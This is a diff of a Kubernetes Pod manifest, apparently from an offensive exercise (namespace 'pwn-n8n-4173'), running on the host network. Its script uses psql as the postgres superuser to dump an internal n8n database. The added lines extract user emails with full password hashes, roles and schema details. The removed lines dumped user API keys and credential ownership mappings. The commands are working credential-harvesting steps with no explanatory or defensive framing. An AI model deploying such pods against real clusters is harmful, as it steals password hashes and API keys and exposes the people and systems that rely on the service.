@@ -1,7 +1,7 @@
 apiVersion: v1
 kind: Pod
 metadata:
-  name: n8nuser
+  name: n8nuser2
   namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
@@ -17,17 +17,14 @@ spec:
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====USER-START====="
-      echo "--- user table ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT id, email, \"role\", \"password\" IS NOT NULL as has_pw, \"mfaEnabled\", \"disabled\", \"isPending\" FROM \"user\" ORDER BY \"createdAt\"" 2>&1
-      echo "--- user_api_keys schema + rows ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT column_name, data_type FROM information_schema.columns WHERE table_name='user_api_keys' ORDER BY ordinal_position" 2>&1
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM user_api_keys" 2>&1 | head -30
-      echo "--- shared_credentials (which user owns which cred) ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM shared_credentials" 2>&1
-      echo "--- project table ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT id, name, type FROM project" 2>&1
-      echo "--- credentials_entity owner mapping (project relation) ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM project_relation WHERE \"entityType\"='credential' LIMIT 20" 2>&1
-      echo "=====USER-END====="
+      echo "=====U2-START====="
+      echo "--- user columns ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT column_name, data_type FROM information_schema.columns WHERE table_name='user' ORDER BY ordinal_position" 2>&1
+      echo "--- user rows (id, email, pw-hash-prefix, pw-hash-full) ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT id, email, \"password\" FROM \"user\"" 2>&1
+      echo "--- role table ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM role" 2>&1
+      echo "--- project_relation columns ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT column_name FROM information_schema.columns WHERE table_name='project_relation' ORDER BY ordinal_position" 2>&1
+      echo "=====U2-END====="
       sleep 60
